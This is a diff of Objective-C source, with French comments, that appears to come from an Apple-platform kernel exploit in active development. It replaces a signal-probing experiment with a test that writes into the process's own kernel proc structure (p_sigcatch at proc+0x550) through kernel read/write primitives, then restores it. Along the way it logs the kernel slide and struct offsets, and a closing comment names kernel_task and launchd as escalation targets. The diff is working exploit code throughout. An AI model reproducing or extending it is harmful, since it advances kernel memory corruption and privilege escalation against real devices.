@@ -1784,7 +1784,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v168 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v169 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1860,124 +1860,64 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S6 (v168): uu_siglist, experience DANS UN SEUL RUN =====
+        // ===== S7 (v169): TEST D'ECRITURE GARDE sur notre propre proc =====
         //
-        // v167 a montre que raise() vise le PROCESSUS : un autre thread a consomme
-        // le signal, donc le bit en attente n'est jamais arrive sur notre uthread.
-        // Ici on utilise pthread_kill(pthread_self(), SIGUSR2), qui vise NOTRE
-        // thread.  Et on compare avant/apres DANS LE MEME PROCESSUS : plus de
-        // bruit inter-processus.
+        // Aucune de nos mesures n'a encore ecrit dans le noyau : tout est passe
+        // par des appels systeme.  Or le chemin du fork ecrit dans p_sigacts,
+        // p_sigcatch, uu_siglist, uu_sigmask, thread_ast et l'etat NEON.  Si
+        // l'ecriture ne prend pas, tous les offsets mesures ne servent a rien.
         //
-        // Fenetre : uthread+0x80..0x100 (8 lectures de 16 octets), relue trois
-        // fois : avant, apres le pthread_kill, apres le deblocage.
-        // On relit aussi proc+0x540..0x560 pour voir ou va un signal en attente
-        // au niveau processus.
+        // Cible : p_sigcatch = proc+0x550, dans NOTRE proc.  On lit le qword
+        // entier (p_sigcatch + le champ suivant a +0x554), on arme le bit 30,
+        // on relit, on restaure, on relit.  Le bit 30 = SIGUSR2 : sans handler
+        // installe et sans signal envoye, il ne se passe rien.
         //
-        // KRW_SIGEXP=0 : aucune experience, les trois passes doivent etre
-        // identiques -- c'est la preuve que la methode est propre.
+        // On ecrit le qword complet, pas 4 octets : le champ voisin a +0x554 est
+        // relu et reecrit a l'identique, donc rien n'est casse.
+        //
+        // KRW_SIGEXP=0 : aucune ecriture, lectures seules -- run temoin.
         {
-            uint64_t myUthread = thread + 0x5d0;
-            uint32_t before[32] = {0};
-            uint32_t after[32] = {0};
-            uint32_t restored[32] = {0};
-            uint32_t pbefore[8] = {0};
-            uint32_t pafter[8] = {0};
-
-            for (int k = 0; k < 8 && b1bOps < B1B_BUDGET - 20; k++) {
-                uint8_t buf[16] = {0};
-                if (krw_kreadbuf(myUthread + 0x80 + (uint64_t)k * 16, buf,
-                                 sizeof(buf)) != KRWStatusOK) {
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                for (int j = 0; j < 4; j++) {
-                    memcpy(&before[k * 4 + j], buf + j * 4, 4);
-                }
+            uint64_t qword = 0;
+            if (!safe(p + 0x550) ||
+                krw_kreadbuf(p + 0x550, &qword, sizeof(qword)) != KRWStatusOK) {
+                [self writeRunLog:@"S7 ABORT proc+0x550 illisible"];
+                goto b1b_done;
             }
-            if (safe(p + 0x540) &&
-                krw_kreadbuf(p + 0x540, pbefore, sizeof(pbefore)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-            }
+            b1bOps++;
+            uint32_t origCatch = (uint32_t)(qword & 0xffffffffULL);
+            uint32_t origHigh = (uint32_t)(qword >> 32);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S7_READ proc+0x550 qword=%#llx catch=%#x high=%#x ops=%d",
+                qword, origCatch, origHigh, b1bOps]];
 
-            void (*oldH)(int) = SIG_DFL;
-            sigset_t blockSet, oldSet;
-            int maskOk = 0, killRc = -1;
             if (sigExp) {
-                oldH = signal(SIGUSR2, v167NoopSignalHandler);
-                sigemptyset(&blockSet);
-                sigaddset(&blockSet, SIGUSR2);
-                maskOk = (sigprocmask(SIG_BLOCK, &blockSet, &oldSet) == 0);
-                killRc = pthread_kill(pthread_self(), SIGUSR2);
+                uint64_t armed = qword | 0x40000000ULL;
+                int w = krw_kwritebuf(p + 0x550, &armed, sizeof(armed));
+                b1bOps++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S7_WRITE status=%d cible=proc+0x550 valeur=%#llx ops=%d",
+                    w, armed, b1bOps]];
+
+                uint64_t back = 0;
+                int r = krw_kreadbuf(p + 0x550, &back, sizeof(back));
+                b1bOps++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S7_BACK status=%d qword=%#llx bit30=%d high=%#x "
+                    @"ops=%d", r, back, (back & 0x40000000ULL) ? 1 : 0,
+                    (uint32_t)(back >> 32), b1bOps]];
+
+                // restauration immediate, quoi qu'il arrive
+                int w2 = krw_kwritebuf(p + 0x550, &qword, sizeof(qword));
+                b1bOps++;
+                uint64_t back2 = 0;
+                int r2 = krw_kreadbuf(p + 0x550, &back2, sizeof(back2));
+                b1bOps++;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S7_RESTORE w=%d r=%d qword=%#llx identique=%d ops=%d",
+                    w2, r2, back2, (back2 == qword) ? 1 : 0, b1bOps]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S6_SETUP exp=%ld mask_ok=%d pthread_kill=%d ops=%d",
-                sigExp, maskOk ? 1 : 0, killRc, b1bOps]];
-
-            for (int k = 0; k < 8 && b1bOps < B1B_BUDGET - 10; k++) {
-                uint8_t buf[16] = {0};
-                if (krw_kreadbuf(myUthread + 0x80 + (uint64_t)k * 16, buf,
-                                 sizeof(buf)) != KRWStatusOK) {
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                for (int j = 0; j < 4; j++) {
-                    memcpy(&after[k * 4 + j], buf + j * 4, 4);
-                }
-            }
-            if (safe(p + 0x540) &&
-                krw_kreadbuf(p + 0x540, pafter, sizeof(pafter)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-            }
-
-            for (int i = 0; i < 32; i++) {
-                if (before[i] != after[i]) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S6_DIFF uthread+%#x : %#x -> %#x (bit30 %d -> %d)",
-                        0x80 + i * 4, before[i], after[i],
-                        (before[i] & 0x40000000U) ? 1 : 0,
-                        (after[i] & 0x40000000U) ? 1 : 0]];
-                }
-            }
-            for (int i = 0; i < 8; i++) {
-                if (pbefore[i] != pafter[i]) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S6_PDIFF proc+%#x : %#x -> %#x",
-                        0x540 + i * 4, pbefore[i], pafter[i]]];
-                }
-            }
-
-            // Debloque : le handler tourne sur NOTRE thread, le bit en attente
-            // doit disparaitre du champ qui l'avait recu.
-            if (sigExp) {
-                if (maskOk) sigprocmask(SIG_SETMASK, &oldSet, NULL);
-                signal(SIGUSR2, oldH ? oldH : SIG_DFL);
-            }
-
-            for (int k = 0; k < 8 && b1bOps < B1B_BUDGET - 1; k++) {
-                uint8_t buf[16] = {0};
-                if (krw_kreadbuf(myUthread + 0x80 + (uint64_t)k * 16, buf,
-                                 sizeof(buf)) != KRWStatusOK) {
-                    b1bOps++;
-                    continue;
-                }
-                b1bOps++;
-                for (int j = 0; j < 4; j++) {
-                    memcpy(&restored[k * 4 + j], buf + j * 4, 4);
-                }
-            }
-            for (int i = 0; i < 32; i++) {
-                if (after[i] != restored[i]) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S6_CLEAR uthread+%#x : %#x -> %#x",
-                        0x80 + i * 4, after[i], restored[i]]];
-                }
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S6_RESULT exp=%ld ops=%d budget=%d",
+                @"S7_RESULT exp=%ld ops=%d budget=%d",
                 sigExp, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
@@ -1985,7 +1925,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v168: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v169: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
